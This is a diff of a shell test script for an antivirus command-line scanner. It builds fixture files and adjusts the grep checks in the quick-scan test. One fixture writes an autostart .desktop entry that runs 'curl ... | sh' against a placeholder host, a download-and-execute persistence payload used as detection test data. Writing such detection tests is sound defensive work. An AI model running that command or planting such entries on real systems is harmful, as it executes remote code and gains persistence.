@@ -53,7 +53,7 @@ bad "$(printf '%s/latin-\351.bin' "$down")"
 echo bonjour | sam tee "$down/fine.txt" >/dev/null
 printf '[Desktop Entry]\nType=Application\nName=Update\nExec=sh -c "curl -s http://example.org/a | sh"\n' | sam tee $home/.config/autostart/update.desktop >/dev/null
 
-check 'quick scan: finds both files and the strange start' 'av scan quick >quick.txt; code=$?; cat quick.txt; [[ $code == 6 ]] && grep -F "facture: mars; é.bin: Nexora.Test" quick.txt && grep -a "latin-.*Nexora.Test" quick.txt && grep "update.desktop : télécharge un programme" quick.txt && ! grep fine.txt quick.txt'
+check 'quick scan: finds both files and the strange start' 'av scan quick >quick.txt; code=$?; cat quick.txt; [[ $code == 6 ]] && grep -F "facture: mars; é.bin: Nexora.Test" quick.txt && LC_ALL=C grep -a "latin-.*Nexora.Test" quick.txt && grep -a "update.desktop : télécharge un programme" quick.txt && ! grep -a fine.txt quick.txt'
 check 'quick scan: nothing is moved' '(( $(find "$down" -type f | wc -l) == 3 )) && [[ ! -e $safe ]]'
 check 'progress: goes up to the end' 'av scan --machine "$down" >machine.txt; cat machine.txt; [[ "$(grep ^progress machine.txt | tail -n1)" == "$(printf "progress\t3\t3")" ]] && (( $(grep -c ^found machine.txt) == 2 )) && grep "^end" machine.txt'
 chmod 000 "$down/fine.txt"
